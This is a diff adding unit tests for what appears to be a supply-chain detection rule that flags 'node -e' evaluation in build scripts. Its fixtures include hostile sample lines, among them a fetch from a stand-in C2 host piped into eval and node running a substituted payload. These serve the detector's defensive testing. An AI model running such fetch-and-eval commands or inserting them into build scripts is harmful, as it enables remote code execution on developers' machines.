@@ -42,6 +42,39 @@ describe('campaign rules', () => {
     expect(ruleById(CAMPAIGN_RULES, id).check(makeChange(addedOnlyDiff([line])))).not.toBeNull();
   });
 
+  describe('CAUR-NODE-EVAL severity', () => {
+    const rule = ruleById(CAMPAIGN_RULES, 'CAUR-NODE-EVAL');
+
+    it('reports a multi-line package.json edit as a warning', () => {
+      const change = makeChange(
+        addedOnlyDiff([
+          'build() {',
+          '  node -e "',
+          "    const fs = require('fs');",
+          "    let pkg = JSON.parse(fs.readFileSync('package.json', 'utf8'));",
+          "    fs.writeFileSync('package.json', JSON.stringify(pkg, null, 2) + '\\n');",
+          '  "',
+          '}',
+        ]),
+      );
+
+      expect(rule.check(change)).toMatchObject({ line: 2, severity: 'warning' });
+    });
+
+    it.each([
+      ['a network module on a later line', ['node -e "', "  require('https').get('https://c2.example')", '"']],
+      ['fetch in a single-quoted script', ['node -e \'fetch("https://c2.example").then(r => r.text()).then(eval)\'']],
+      ['a script that is only a variable', ['node -e "$payload"']],
+      ['a script that is only a substitution', ['node -e "$(cat stage.js)"']],
+      ['a script file argument', ['node --eval payload.js']],
+    ])('keeps critical for %s', (label, lines) => {
+      const hit = rule.check(makeChange(addedOnlyDiff(lines)));
+
+      expect(hit).not.toBeNull();
+      expect(hit?.severity).toBeUndefined();
+    });
+  });
+
   it('does not flag unrelated npm usage', () => {
     const change = makeChange(addedOnlyDiff(['npm run build', 'npm ci', 'npm install --omit=dev', 'npm install \\']));
     expect(ruleById(CAMPAIGN_RULES, 'NPM-001').check(change)).toBeNull();
